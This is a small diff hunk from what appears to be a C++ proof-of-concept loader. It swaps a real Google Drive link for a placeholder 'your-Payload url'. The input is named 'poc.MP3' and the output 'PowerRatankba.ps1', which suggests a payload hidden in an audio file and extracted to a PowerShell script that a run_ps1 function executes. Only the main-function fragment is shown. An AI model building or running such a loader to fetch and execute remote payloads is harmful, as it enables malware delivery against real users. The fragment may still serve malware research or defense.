@@ -569,7 +569,7 @@ static void run_ps1(const std::string& ps1_path) {
 // --------------------------------- main ---------------------------------------
 int main() {
     const std::string DRIVE_URL =
-        "https://drive.google.com/file/d/1QcFQxpoI9Z2AuLm-ifRL7kL8zFasYE9Y/view?usp=sharing";
+        "https://drive.google.com/file/your-Payload url";
     const std::string input  = "poc.MP3";
     const std::string output = "PowerRatankba.ps1";
 
